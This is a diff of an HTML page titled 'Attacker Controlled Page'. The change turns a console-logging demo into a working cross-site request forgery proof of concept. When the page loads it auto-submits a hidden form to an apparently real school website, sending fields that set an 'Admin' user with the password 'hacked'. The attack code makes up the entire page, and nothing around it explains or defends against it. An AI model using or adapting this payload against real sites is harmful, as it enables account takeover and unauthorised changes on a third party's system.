@@ -2,28 +2,18 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>Form Submission</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Attacker Controlled Page</title>
 </head>
 <body>
-    <form id="evil">
+    <form method="post" action="https://projekttage.ahs.ams-wien.at/" id="evil">
         <input type="hidden" name="vn" value="Admin">
         <input type="hidden" name="nn" value="User">
         <input type="hidden" name="pw" value="hacked">
         <input type="hidden" name="login_pw" value="1">
     </form>
     <script>
-        document.addEventListener("DOMContentLoaded", function() {
-            const form = document.getElementById("evil");
-            const formData = new FormData(form);
-            const data = {
-                vn: formData.get('vn'),
-                nn: formData.get('nn'),
-                pw: formData.get('pw'),
-                login_pw: formData.get('login_pw')
-            };
-
-            console.log(data); // Log the data to the console
-        });
+        document.getElementById("evil").submit();
     </script>
 </body>
 </html>
